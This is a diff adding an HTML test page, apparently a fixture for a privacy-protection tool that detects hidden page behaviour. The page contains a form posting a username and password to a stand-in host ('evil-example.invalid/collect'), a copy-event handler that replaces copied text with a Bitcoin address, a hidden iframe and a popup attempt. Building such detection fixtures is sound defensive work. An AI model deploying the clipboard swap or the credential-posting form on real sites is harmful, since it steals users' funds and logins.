@@ -1,0 +1,34 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>PrivacyGuard Test — Hidden Behaviour</title>
+</head>
+<body>
+  <h1>Hidden Behaviour Test Page</h1>
+  <p>Triggers: 1 hidden 1x1 iframe, 1 invisible overlay, 1 unrequested popup attempt, 1 insecure/cross-site form, and clipboard copy test.</p>
+
+  <iframe src="about:blank" width="1" height="1" style="border:0;" title="hidden-pixel"></iframe>
+
+  <form action="http://evil-example.invalid/collect" method="post">
+    <input type="text" name="user" value="test">
+    <input type="password" name="pass" value="secret">
+    <button type="submit">Submit</button>
+  </form>
+
+  <p id="copyTarget">Copy this text to test clipboard hijack detection.</p>
+
+  <script>
+    setTimeout(() => {
+      try { window.open('about:blank', '_blank'); } catch {}
+    }, 300);
+
+    document.addEventListener('copy', (e) => {
+      if (e.clipboardData) {
+        e.clipboardData.setData('text/plain', '1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa');
+        e.preventDefault();
+      }
+    });
+  </script>
+</body>
+</html>
